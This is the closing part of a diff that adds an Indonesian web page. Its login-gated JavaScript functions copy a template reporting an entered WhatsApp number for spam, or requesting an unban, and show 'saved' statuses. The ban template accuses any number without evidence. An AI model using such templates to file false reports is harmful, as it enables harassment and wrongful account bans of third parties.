+            if (!isLoggedIn) return;
+            
+            const result = document.getElementById('bandingResult');
+            result.innerHTML = `<div class="info-row"><span class="info-label">STATUS</span><span class="info-value success">✅ BANDING TERSIMPAN</span></div>`;
+            totalBanding++;
+            updateStats();
+        }
+
+        // 9. Ban
+        function copyBan() {
+            if (!isLoggedIn) return;
+            
+            const nomor = document.getElementById('banNomor').value;
+            const jenis = document.getElementById('banJenis').value;
+            const teks = jenis === 'ban' 
+                ? `Kepada Tim WhatsApp Security,\n\nSaya melaporkan nomor ${nomor} karena spam.\nMohon segera ditindak.`
+                : `Kepada Tim WhatsApp Support,\n\nSaya meminta unban untuk nomor ${nomor}. Terima kasih.`;
+            navigator.clipboard.writeText(teks);
+            alert('✅ TEKS LAPORAN DI-COPY!');
+        }
+
+        function kirimBan() {
+            if (!isLoggedIn) return;
+            
+            const result = document.getElementById('banResult');
+            result.innerHTML = `<div class="info-row"><span class="info-label">STATUS</span><span class="info-value success">✅ LAPORAN TERSIMPAN</span></div>`;
+            totalBan++;
+            updateStats();
+        }
+    </script>
+</body>
+</html>
